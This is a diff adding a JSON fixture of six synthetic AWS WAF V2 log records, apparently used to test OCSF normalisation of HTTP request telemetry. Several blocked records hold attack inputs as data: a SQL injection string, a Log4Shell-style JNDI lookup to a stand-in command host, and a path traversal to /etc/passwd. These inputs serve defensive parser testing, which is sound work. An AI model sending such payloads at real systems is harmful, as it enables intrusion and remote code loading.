@@ -1,0 +1,22 @@
+{
+  "id": "aws_waf_v2_json",
+  "category": "network_firewall_sase_routing",
+  "vendor": "AWS WAF V2",
+  "description": "Enterprise network firewall sase routing telemetry (JSON) for AWS WAF V2 [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    4002
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "http_request.http_method"
+  ],
+  "samples": [
+    "{\"timestamp\":1795875721100,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"AWS-AWSManagedRulesSQLiRuleSet\",\"terminatingRuleType\":\"MANAGED_RULE_GROUP\",\"action\":\"BLOCK\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"203.0.113.77\",\"country\":\"US\",\"headers\":[{\"name\":\"Host\",\"value\":\"api.example.com\"},{\"name\":\"User-Agent\",\"value\":\"sqlmap/1.8\"}],\"uri\":\"/v2/orders\",\"args\":\"id=1%20OR%201=1--\",\"httpVersion\":\"HTTP/1.1\",\"httpMethod\":\"GET\",\"requestId\":\"waf-req-0001\"}}",
+    "{\"timestamp\":1795875725200,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"Default_Action\",\"terminatingRuleType\":\"REGULAR\",\"action\":\"ALLOW\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"203.0.113.15\",\"country\":\"US\",\"headers\":[{\"name\":\"Host\",\"value\":\"api.example.com\"},{\"name\":\"User-Agent\",\"value\":\"Mozilla/5.0\"}],\"uri\":\"/v2/orders/98412\",\"args\":\"\",\"httpVersion\":\"HTTP/2.0\",\"httpMethod\":\"GET\",\"requestId\":\"waf-req-0002\"}}",
+    "{\"timestamp\":1795875730300,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"AWS-AWSManagedRulesKnownBadInputsRuleSet\",\"terminatingRuleType\":\"MANAGED_RULE_GROUP\",\"action\":\"BLOCK\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"192.0.2.88\",\"country\":\"DE\",\"headers\":[{\"name\":\"Host\",\"value\":\"portal.example.com\"},{\"name\":\"User-Agent\",\"value\":\"${jndi:ldap://c2.example.net/a}\"}],\"uri\":\"/login\",\"args\":\"\",\"httpVersion\":\"HTTP/1.1\",\"httpMethod\":\"POST\",\"requestId\":\"waf-req-0003\"}}",
+    "{\"timestamp\":1795875735400,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"RateLimit-API-Global\",\"terminatingRuleType\":\"RATE_BASED\",\"action\":\"BLOCK\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"203.0.113.199\",\"country\":\"NL\",\"headers\":[{\"name\":\"Host\",\"value\":\"api.example.com\"},{\"name\":\"User-Agent\",\"value\":\"python-httpx/0.27\"}],\"uri\":\"/v2/search\",\"args\":\"q=secret\",\"httpVersion\":\"HTTP/2.0\",\"httpMethod\":\"GET\",\"requestId\":\"waf-req-0004\"}}",
+    "{\"timestamp\":1795875740500,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"AWS-AWSManagedRulesCommonRuleSet\",\"terminatingRuleType\":\"MANAGED_RULE_GROUP\",\"action\":\"BLOCK\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"2001:db8:dead::77\",\"country\":\"GB\",\"headers\":[{\"name\":\"Host\",\"value\":\"www.example.com\"},{\"name\":\"User-Agent\",\"value\":\"curl/8.7.1\"}],\"uri\":\"/../../etc/passwd\",\"args\":\"\",\"httpVersion\":\"HTTP/1.1\",\"httpMethod\":\"GET\",\"requestId\":\"waf-req-0005\"}}",
+    "{\"timestamp\":1795875745600,\"formatVersion\":1,\"webaclId\":\"arn:aws:wafv2:us-east-1:111122223333:regional/webacl/prod-api-acl/0001\",\"terminatingRuleId\":\"Default_Action\",\"terminatingRuleType\":\"REGULAR\",\"action\":\"ALLOW\",\"httpSourceName\":\"ALB\",\"httpSourceId\":\"111122223333-app/prod-web-alb/50dc6c49\",\"httpRequest\":{\"clientIp\":\"198.51.100.44\",\"country\":\"US\",\"headers\":[{\"name\":\"Host\",\"value\":\"api.example.com\"},{\"name\":\"User-Agent\",\"value\":\"Go-http-client/2.0\"}],\"uri\":\"/v2/webhooks\",\"args\":\"\",\"httpVersion\":\"HTTP/2.0\",\"httpMethod\":\"POST\",\"requestId\":\"waf-req-0006\"}}"
+  ]
+}
